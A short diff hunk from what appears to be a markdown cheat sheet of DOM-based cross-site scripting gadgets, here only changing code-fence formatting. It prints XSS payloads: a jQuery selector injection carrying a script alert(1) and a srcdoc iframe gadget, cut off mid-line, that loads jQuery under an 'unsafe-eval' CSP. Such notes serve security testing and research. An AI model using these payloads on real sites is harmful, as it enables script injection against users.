@@ -67,12 +67,12 @@ normally.
 
 **CSP req:** `unsafe-eval`
 
-```
+```text
 # Direct jQuery selector injection
 burpdomxss input[value='">\<script>alert(1)//>\"']
 ```
 
-```
+```text
 # srcdoc iframe gadget
 input[value='">\<iframe srcdoc=
   &lt;script/src=https://static.target.example.com/js/jquery-2.2.4.min.js&gt;&lt;/script&gt;
